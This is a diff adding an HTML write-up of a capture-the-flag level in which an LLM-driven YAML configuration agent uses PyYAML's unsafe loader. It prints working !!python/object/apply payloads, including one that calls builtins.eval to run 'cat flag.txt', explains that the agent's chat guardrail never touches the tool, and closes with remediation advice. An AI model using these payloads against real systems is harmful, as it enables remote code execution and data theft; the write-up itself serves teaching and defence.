@@ -1,0 +1,54 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Level 6 — The Shape Shifter</title>
+<style>
+body{font:15px/1.6 Georgia,'Times New Roman',serif;color:#000;background:#fff;max-width:820px;margin:0 auto;padding:34px 44px 60px}
+h1{font-size:23px;margin:0 0 6px} h2{font-size:17px;border-bottom:1px solid #000;padding-bottom:3px;margin-top:26px}
+code{font-family:Menlo,Consolas,"Courier New",monospace;font-size:12.5px}
+pre{font-family:Menlo,Consolas,"Courier New",monospace;font-size:11.5px;line-height:1.5;border:1px solid #000;
+    background:#fff;padding:9px 11px;white-space:pre-wrap;word-break:break-word;overflow-x:auto;margin:8px 0}
+pre code{font-size:11.5px}
+table{border-collapse:collapse;width:100%;font-size:12.5px;margin:10px 0} th,td{border:1px solid #000;padding:6px 8px;text-align:left}
+img{max-width:100%;border:1px solid #000;display:block;margin:12px 0}
+blockquote{border-left:3px solid #999;margin:10px 0;padding:2px 12px;color:#333}
+ul,ol{padding-left:22px} li{margin:4px 0}
+a{color:#0000ee}
+</style>
+</head>
+<body>
+<h1>Level 6 — The Shape Shifter</h1>
+<p><strong>Track:</strong> Expert · <strong>Severity:</strong> High (CVSS 3.1 8.8) · <strong>Flag:</strong> <code>flag-1b3f40</code> · <strong>OWASP-LLM 2025:</strong> LLM06 Excessive Agency</p>
+<p>A config processor parses your YAML with a full/unsafe loader, so PyYAML <code>!!python/...</code> object tags execute. Confirm the loader is unsafe, then run a command and read the flag.</p>
+<h2>Reproduction</h2>
+<p>Paste each as the YAML config input:</p>
+<ol>
+<li><strong>Send</strong></li>
+</ol>
+<p><code>yaml
+   key: !!python/object/apply:os.getcwd []</code></p>
+<p>→ <code>✅ Configuration processed successfully. Found 1 configuration key: key</code> — the tag resolved → full/unsafe loader, not <code>safe_load</code>.
+2. <strong>Send</strong></p>
+<p><code>yaml
+   !!python/object/apply:builtins.eval ["__import__('os').popen('cat flag.txt').read()"]</code></p>
+<p>→ <code>Summary: Type: string, Value: flag-1b3f40</code> → MISSION ACCOMPLISHED.
+3. Submit <code>flag-1b3f40</code> in the level UI.</p>
+<p>The model's chat guardrail is irrelevant — it will refuse to "reveal its instructions" while the tool underneath runs arbitrary Python. Safety was attached to the conversation, not the capability.</p>
+<h2>Screenshots</h2>
+<p><img alt="The level — a YAML configuration agent" src="../screenshots/L6-shape-shifter/01-intro.png" /></p>
+<p><img alt="builtins.eval runs cat flag.txt and returns the flag as the value" src="../screenshots/L6-shape-shifter/03-exploit-flag.png" /></p>
+<h2>Analysis</h2>
+<ul>
+<li><strong>Root cause:</strong> <code>yaml.load()</code> without <code>SafeLoader</code> — insecure deserialization. Object tags instantiate objects and invoke arbitrary callables during parsing.</li>
+<li><strong>Impact:</strong> full RCE on the tool backend. Any real YAML-ingestion path (CI/CD, k8s/Helm, webhooks) with this loader is game over.</li>
+<li><strong>Severity:</strong> CVSS 3.1 <strong>8.8 High</strong> — <code>AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H</code> (class is 9.8 Critical).</li>
+<li><strong>OWASP-LLM 2025:</strong> LLM06 Excessive Agency; LLM05 Improper Output Handling; LLM02 (impact).</li>
+<li><strong>CWE:</strong> CWE-502 Deserialization of Untrusted Data, CWE-94, CWE-95.</li>
+<li><strong>MITRE ATLAS:</strong> AML.T0053, AML.T0050, AML.T0051.000.</li>
+</ul>
+<h2>Remediation</h2>
+<p>Use <code>yaml.safe_load()</code> for untrusted input. Never enable Python object tags. Validate parsed config against a strict schema and reject unknown keys. Put the guardrail on the capability (the parser), not the conversation.</p>
+</body>
+</html>
